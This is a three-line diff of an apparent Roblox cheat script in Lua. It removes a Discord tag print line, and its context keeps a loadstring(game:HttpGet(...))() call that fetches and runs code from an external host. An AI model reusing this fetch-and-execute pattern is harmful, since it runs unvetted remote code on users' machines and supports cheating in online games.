@@ -1,4 +1,3 @@
-print('discord.gg/25ms was here')
 local _Players = game:GetService('Players')
 local u3 = loadstring(game:HttpGet('http://you.whimper.xyz/sources/blitz/orionx'))()
 local _Debris = game:GetService('Debris')
